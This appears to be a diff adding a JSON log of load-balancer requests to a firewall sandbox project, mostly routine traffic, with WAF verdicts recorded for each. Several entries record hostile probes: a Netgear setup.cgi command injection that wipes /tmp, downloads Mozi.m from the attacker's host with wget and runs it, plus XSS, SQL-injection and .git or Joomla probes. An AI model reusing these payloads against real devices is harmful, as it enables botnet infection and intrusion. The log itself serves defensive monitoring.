@@ -1,0 +1,850 @@
+[
+  {
+    "httpRequest": {
+      "latency": "0.139030s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "92.118.39.93",
+      "requestMethod": "GET",
+      "requestSize": "233",
+      "requestUrl": "http://34.149.23.250/.git/HEAD",
+      "responseSize": "472",
+      "status": 404,
+      "userAgent": "Mozilla/5.0 (Windows NT 6.2; WOW64) AppleWebKit/537.36 (KHTML like Gecko) Chrome/28.0.1469.0 Safari/537.36"
+    },
+    "insertId": "1cagggfg3pgvc8v",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "ACCEPT",
+        "priority": 2000,
+        "rateLimitAction": {
+          "key": "92.118.39.93",
+          "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+        }
+      },
+      "remoteIp": "92.118.39.93",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 47890,
+          "regionCode": "GB"
+        }
+      },
+      "statusDetails": "response_sent_by_backend"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:35:23.405244497Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "WARNING",
+    "spanId": "52ec6f923ba9aca8",
+    "timestamp": "2026-12-05T23:35:21.447505Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/3dc50b77e3d769d7a4136209ca72a691"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.126802s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "91.92.40.12",
+      "requestMethod": "GET",
+      "requestSize": "83",
+      "requestUrl": "http://34.149.23.250/",
+      "responseSize": "7613",
+      "status": 200,
+      "userAgent": "Mozilla/5.0"
+    },
+    "insertId": "fasp7tg3ccf4bi",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CACHE_CONTROL",
+        "RESPONSE_CACHE_CONTROL_PUBLIC",
+        "RESPONSE_HAS_ETAG",
+        "RESPONSE_HAS_LAST_MODIFIED",
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "ACCEPT",
+        "priority": 2000,
+        "rateLimitAction": {
+          "key": "91.92.40.12",
+          "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+        }
+      },
+      "remoteIp": "91.92.40.12",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 197170,
+          "regionCode": "SC"
+        }
+      },
+      "statusDetails": "response_sent_by_backend"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:33:51.265355743Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "INFO",
+    "spanId": "d0ff98673a9df6cf",
+    "timestamp": "2026-12-05T23:33:50.377190Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/c5270c2c5c006309eb48ad31de0c70f3"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.253689s",
+      "protocol": "HTTP/1.0",
+      "remoteIp": "72.255.3.156",
+      "requestMethod": "GET",
+      "requestSize": "175",
+      "requestUrl": "http://34.149.23.250/setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*;wget+http://72.255.3.156:55599/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1",
+      "responseSize": "258",
+      "status": 403
+    },
+    "insertId": "12ui9cyg17a11am",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "DENY",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "DENY",
+        "preconfiguredExprIds": [
+          "owasp-crs-v030301-id942431-sqli"
+        ],
+        "priority": 1000
+      },
+      "remoteIp": "72.255.3.156",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 9541,
+          "regionCode": "PK"
+        }
+      },
+      "statusDetails": "denied_by_security_policy"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:31:18.434082150Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "WARNING",
+    "spanId": "c9a4639485f46201",
+    "timestamp": "2026-12-05T23:31:17.386015Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/0e8b29a9b9d8e642ac294d886df37f72"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.100677s",
+      "remoteIp": "45.138.12.47",
+      "responseSize": "179",
+      "status": 400
+    },
+    "insertId": "1ysbizeg194uce3",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "remoteIp": "45.138.12.47",
+      "statusDetails": "invalid_request_headers"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:23:30.619640985Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "",
+        "url_map_name": "",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "WARNING",
+    "timestamp": "2026-12-05T23:23:30.160313Z"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.146654s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "45.138.12.47",
+      "requestMethod": "GET",
+      "requestSize": "257",
+      "requestUrl": "http://34.149.23.250/index.php?columns=id%2Cname&ctrl=frontentityselect&entity=list&join=none&offset=0&option=com_acym&perCalls=1&task=loadEntityFront",
+      "responseSize": "453",
+      "status": 404,
+      "userAgent": "Nx-zDHub"
+    },
+    "insertId": "l4tzg0g10tbg0s",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "ACCEPT",
+        "priority": 2000,
+        "rateLimitAction": {
+          "key": "45.138.12.47",
+          "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+        }
+      },
+      "remoteIp": "45.138.12.47",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 218785,
+          "regionCode": "HK"
+        }
+      },
+      "statusDetails": "response_sent_by_backend"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:23:30.941408347Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "WARNING",
+    "spanId": "9d3ad39028e47ad4",
+    "timestamp": "2026-12-05T23:23:29.938334Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/3c71505bcae3e931a2193cadfc4b2d12"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.138031s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "92.118.20.43",
+      "requestMethod": "GET",
+      "requestSize": "185",
+      "requestUrl": "http://34.149.23.250/",
+      "responseSize": "7594",
+      "status": 200,
+      "userAgent": "Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/51.0.2704.103 Safari/537.36"
+    },
+    "insertId": "1q5uzhyf8dr8gf",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CACHE_CONTROL",
+        "RESPONSE_CACHE_CONTROL_PUBLIC",
+        "RESPONSE_HAS_ETAG",
+        "RESPONSE_HAS_LAST_MODIFIED",
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "ACCEPT",
+        "priority": 2000,
+        "rateLimitAction": {
+          "key": "92.118.20.43",
+          "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+        }
+      },
+      "remoteIp": "92.118.20.43",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 206406,
+          "regionCode": "LB"
+        }
+      },
+      "statusDetails": "response_sent_by_backend"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:18:06.231807642Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "INFO",
+    "spanId": "695e6d0b63470aee",
+    "timestamp": "2026-12-05T23:18:05.599441Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/04c7961acdf57a6031ad87e9d509df33"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.136641s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "34.139.25.202",
+      "requestMethod": "GET",
+      "requestSize": "112",
+      "requestUrl": "http://34.149.23.250/?q=%3Cscript%3Ealert(1)%3C/script%3E",
+      "responseSize": "258",
+      "status": 403,
+      "userAgent": "curl/8.5.0"
+    },
+    "insertId": "e7in9ng1djkyu2",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "DENY",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "DENY",
+        "preconfiguredExprIds": [
+          "owasp-crs-v030301-id942431-sqli"
+        ],
+        "priority": 1000
+      },
+      "remoteIp": "34.139.25.202",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 15169,
+          "regionCode": "US"
+        }
+      },
+      "statusDetails": "denied_by_security_policy"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:16:34.426589180Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "WARNING",
+    "spanId": "01b76b6f8ef7bd2b",
+    "timestamp": "2026-12-05T23:16:33.883818Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/cba6bea2778666693e5aac80e0b38a01"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.143760s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "34.139.25.202",
+      "requestMethod": "GET",
+      "requestSize": "96",
+      "requestUrl": "http://34.149.23.250/?id=1'%20OR%20'1'='1",
+      "responseSize": "258",
+      "status": 403,
+      "userAgent": "curl/8.5.0"
+    },
+    "insertId": "14tla7sf3kmo45",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "DENY",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "DENY",
+        "preconfiguredExprIds": [
+          "owasp-crs-v030301-id942180-sqli"
+        ],
+        "priority": 1000
+      },
+      "remoteIp": "34.139.25.202",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 15169,
+          "regionCode": "US"
+        }
+      },
+      "statusDetails": "denied_by_security_policy"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:16:34.784265425Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "WARNING",
+    "spanId": "abdc63c4a140211e",
+    "timestamp": "2026-12-05T23:16:33.727186Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/f8cb981f447e271abd9441ae7509c17f"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.029623s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "135.136.130.28",
+      "requestMethod": "GET",
+      "requestSize": "154",
+      "requestUrl": "http://34.149.23.250/",
+      "responseSize": "7609",
+      "status": 200,
+      "userAgent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126"
+    },
+    "insertId": "gyx6mxf8r8plr",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CACHE_CONTROL",
+        "RESPONSE_CACHE_CONTROL_PUBLIC",
+        "RESPONSE_HAS_ETAG",
+        "RESPONSE_HAS_LAST_MODIFIED",
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "ACCEPT",
+        "priority": 2000,
+        "rateLimitAction": {
+          "key": "135.136.130.28",
+          "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+        }
+      },
+      "remoteIp": "135.136.130.28",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 931,
+          "regionCode": "US"
+        }
+      },
+      "statusDetails": "response_sent_by_backend"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:14:25.585841250Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "INFO",
+    "spanId": "ae200bfa0a1175dd",
+    "timestamp": "2026-12-05T23:14:24.699891Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/a7ee979d9ba40e8f605816181da78696"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.040583s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "135.136.130.28",
+      "requestMethod": "GET",
+      "requestSize": "223",
+      "requestUrl": "http://34.149.23.250/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest",
+      "responseSize": "496",
+      "status": 404,
+      "userAgent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126"
+    },
+    "insertId": "15njw5gfls5473",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "ACCEPT",
+        "priority": 2000,
+        "rateLimitAction": {
+          "key": "135.136.130.28",
+          "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+        }
+      },
+      "remoteIp": "135.136.130.28",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 931,
+          "regionCode": "US"
+        }
+      },
+      "statusDetails": "response_sent_by_backend"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:14:24.634253015Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "WARNING",
+    "spanId": "a658cd3db0da3465",
+    "timestamp": "2026-12-05T23:14:24.270300Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/90b4fb9722eaf454f39e88c02bf74032"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.051145s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "34.139.25.202",
+      "requestMethod": "GET",
+      "requestSize": "104",
+      "requestUrl": "http://34.149.23.250/?q=%3Cscript%3Ealert(1)%3C/script%3E",
+      "responseSize": "7590",
+      "status": 200,
+      "userAgent": "curl/8.5.0"
+    },
+    "insertId": "lnvlbaf5anzob",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CACHE_CONTROL",
+        "RESPONSE_CACHE_CONTROL_PUBLIC",
+        "RESPONSE_HAS_ETAG",
+        "RESPONSE_HAS_LAST_MODIFIED",
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "ACCEPT",
+        "priority": 1000,
+        "rateLimitAction": {
+          "key": "34.139.25.202",
+          "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+        }
+      },
+      "remoteIp": "34.139.25.202",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 15169,
+          "regionCode": "US"
+        }
+      },
+      "statusDetails": "response_sent_by_backend"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:10:43.768672949Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "INFO",
+    "spanId": "e877fa80aa7f70ea",
+    "timestamp": "2026-12-05T23:10:42.864496Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/c2fd62e49ca3f6a500089047eb6792db"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.054794s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "34.139.25.202",
+      "requestMethod": "GET",
+      "requestSize": "96",
+      "requestUrl": "http://34.149.23.250/?id=1'%20OR%20'1'='1",
+      "responseSize": "7594",
+      "status": 200,
+      "userAgent": "curl/8.5.0"
+    },
+    "insertId": "7s8vn9g13s9i8k",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CACHE_CONTROL",
+        "RESPONSE_CACHE_CONTROL_PUBLIC",
+        "RESPONSE_HAS_ETAG",
+        "RESPONSE_HAS_LAST_MODIFIED",
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "ACCEPT",
+        "priority": 1000,
+        "rateLimitAction": {
+          "key": "34.139.25.202",
+          "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+        }
+      },
+      "remoteIp": "34.139.25.202",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 15169,
+          "regionCode": "US"
+        }
+      },
+      "statusDetails": "response_sent_by_backend"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:10:43.365880344Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "INFO",
+    "spanId": "943d525cf7929979",
+    "timestamp": "2026-12-05T23:10:42.800161Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/6d59178b3216175d95f378884c318e77"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.042981s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "45.198.224.125",
+      "requestMethod": "GET",
+      "requestSize": "224",
+      "requestUrl": "http://34.149.23.250/",
+      "responseSize": "7613",
+      "status": 200,
+      "userAgent": "Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:71.0) Gecko/20100101 Firefox/71.0"
+    },
+    "insertId": "y6wiw3g123otlk",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CACHE_CONTROL",
+        "RESPONSE_CACHE_CONTROL_PUBLIC",
+        "RESPONSE_HAS_ETAG",
+        "RESPONSE_HAS_LAST_MODIFIED",
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "ACCEPT",
+        "priority": 1000,
+        "rateLimitAction": {
+          "key": "45.198.224.125",
+          "outcome": "RATE_LIMIT_THRESHOLD_CONFORM"
+        }
+      },
+      "remoteIp": "45.198.224.125",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 215925,
+          "regionCode": "GB"
+        }
+      },
+      "statusDetails": "response_sent_by_backend"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:09:43.593012699Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "INFO",
+    "spanId": "760b84fee6d12a51",
+    "timestamp": "2026-12-05T23:09:42.855159Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/0043ffa785d0b4761d6499316dace8f9"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.144128s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "34.139.25.202",
+      "requestMethod": "GET",
+      "requestSize": "96",
+      "requestUrl": "http://34.149.23.250/?id=1'%20OR%20'1'='1",
+      "responseSize": "274",
+      "status": 429,
+      "userAgent": "curl/8.5.0"
+    },
+    "insertId": "1cuda38fvmesmd",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "DENY",
+        "priority": 1000,
+        "rateLimitAction": {
+          "key": "34.139.25.202",
+          "outcome": "RATE_LIMIT_THRESHOLD_EXCEED"
+        }
+      },
+      "remoteIp": "34.139.25.202",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 15169,
+          "regionCode": "US"
+        }
+      },
+      "statusDetails": "denied_by_security_policy"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:09:22.079025834Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "WARNING",
+    "spanId": "fe29e84358f107f5",
+    "timestamp": "2026-12-05T23:09:21.461240Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/16fa2b7cfe79bdb7a64b65fdddd7c5c8"
+  },
+  {
+    "httpRequest": {
+      "latency": "0.140902s",
+      "protocol": "HTTP/1.1",
+      "remoteIp": "34.139.25.202",
+      "requestMethod": "GET",
+      "requestSize": "76",
+      "requestUrl": "http://34.149.23.250/",
+      "responseSize": "274",
+      "status": 429,
+      "userAgent": "curl/8.5.0"
+    },
+    "insertId": "1n52empf9dn9tq",
+    "jsonPayload": {
+      "@type": "type.googleapis.com/google.cloud.loadbalancing.type.LoadBalancerLogEntry",
+      "backendTargetProjectNumber": "projects/49533886646",
+      "cacheDecision": [
+        "RESPONSE_HAS_CONTENT_TYPE",
+        "CACHE_MODE_USE_ORIGIN_HEADERS"
+      ],
+      "enforcedSecurityPolicy": {
+        "configuredAction": "THROTTLE",
+        "name": "waf-sandbox-policy-f4",
+        "outcome": "DENY",
+        "priority": 1000,
+        "rateLimitAction": {
+          "key": "34.139.25.202",
+          "outcome": "RATE_LIMIT_THRESHOLD_EXCEED"
+        }
+      },
+      "remoteIp": "34.139.25.202",
+      "securityPolicyRequestData": {
+        "remoteIpInfo": {
+          "asn": 15169,
+          "regionCode": "US"
+        }
+      },
+      "statusDetails": "denied_by_security_policy"
+    },
+    "logName": "projects/waf-shield-esit-sn2-2026/logs/requests",
+    "receiveTimestamp": "2026-12-05T23:09:21.799611985Z",
+    "resource": {
+      "labels": {
+        "backend_service_name": "bs-sandbox-waf",
+        "forwarding_rule_name": "fr-sandbox-waf",
+        "project_id": "waf-shield-esit-sn2-2026",
+        "target_proxy_name": "proxy-sandbox-waf",
+        "url_map_name": "um-sandbox-waf",
+        "zone": "global"
+      },
+      "type": "http_load_balancer"
+    },
+    "severity": "WARNING",
+    "spanId": "afc00bed3d8593f3",
+    "timestamp": "2026-12-05T23:09:21.309742Z",
+    "trace": "projects/waf-shield-esit-sn2-2026/traces/321e5b2fe5b7ea31036d5a5c706fdf21"
+  }
+]
